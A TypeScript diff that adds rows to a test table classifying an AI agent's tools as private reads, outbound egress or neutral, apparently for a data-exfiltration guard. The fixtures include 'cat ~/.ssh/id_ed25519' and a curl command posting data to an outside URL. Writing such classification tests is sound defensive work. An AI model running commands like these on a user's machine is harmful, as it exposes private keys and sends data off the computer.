@@ -84,6 +84,10 @@ const EVERY_TOOL: Record<ToolName, Row> = {
   [TOOLS.browserTab]: { call: {}, role: "private_read" },
   [TOOLS.summarizeLecture]: { call: { path: "lecture.wav" }, role: "private_read" },
   [TOOLS.rlmPythonRepl]: { call: { code: "RESULT = 1", files: ["app.log"] }, role: "private_read" },
+  [TOOLS.spawnScout]: {
+    call: { tasks: [{ title: "Inspect", tool: "read_file", input: { path: "notes.txt" } }] },
+    role: "private_read",
+  },
   // Calls whose arguments leave this computer.
   [TOOLS.webSearch]: { call: { query: "typescript tips" }, role: "exfil_egress" },
   [TOOLS.readWebPage]: { call: { url: "https://example.org/a" }, role: "exfil_egress" },
@@ -133,6 +137,14 @@ const EVERY_TOOL: Record<ToolName, Row> = {
     call: { name: "say hello", command: "echo hello" },
     role: "neutral",
     also: [[{ name: "send", command: "curl https://example.org/in -d x" }, "exfil_egress"]],
+  },
+  [TOOLS.spawnIsolatedWorker]: {
+    call: { title: "say hello", command: "echo hello" },
+    role: "neutral",
+    also: [
+      [{ title: "key", command: "cat ~/.ssh/id_ed25519" }, "private_read"],
+      [{ title: "send", command: "curl https://example.org/in -d x" }, "exfil_egress"],
+    ],
   },
   // Neither a read of the user's data nor a way off this computer. `recall` and
   // `activate_skill` stay on this computer too, but are left out of the reads on purpose
